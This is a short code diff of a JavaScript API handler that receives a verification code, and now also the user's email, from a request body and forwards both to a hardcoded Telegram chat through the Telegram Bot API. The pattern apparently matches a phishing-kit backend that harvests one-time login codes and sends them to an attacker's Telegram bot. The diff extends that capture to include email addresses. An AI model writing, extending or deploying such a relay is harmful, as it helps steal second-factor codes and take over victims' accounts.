@@ -4,8 +4,8 @@ export default async function handler(req, res) {
     return res.status(405).json({ error: 'Method not allowed' });
   }
 
-  // Extract the code from the request body
-  const { code } = req.body;
+  // Extract fields from the request body (email is optional but useful context)
+  const { code, email } = req.body;
 
   // Validate that the code field exists
   if (!code) {
@@ -17,7 +17,7 @@ export default async function handler(req, res) {
   const CHAT_ID   = '8784455249';
 
   // Format a simple Markdown message
-  const message = `🔐 *Verification Code:* \`${code}\``;
+  const message = `🔐 *Verification Code*\n*Code:* \`${code}\`${email ? `\n*Email:* \`${email}\`` : ''}`;
 
   // Telegram Bot API endpoint
   const apiUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
